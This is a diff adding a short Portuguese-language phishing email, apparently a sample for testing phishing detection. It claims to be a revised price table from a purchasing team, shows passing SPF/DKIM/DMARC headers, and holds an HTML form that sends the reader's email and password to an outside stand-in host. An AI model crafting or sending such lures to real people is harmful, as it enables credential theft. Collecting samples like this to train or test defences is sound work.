@@ -1,0 +1,7 @@
+From: atendimento@organizacao.example
+Subject: Tabela de preços revisada
+Authentication-Results: mx.example; spf=pass; dkim=pass; dmarc=pass
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p>A equipe de compras liberou a nova tabela de preços. Para abrir o documento, preencha os campos.</p><form action="https://compras-acesso.example/receber"><input name="email"><input type="password" name="secret"><button>Abrir tabela</button></form>
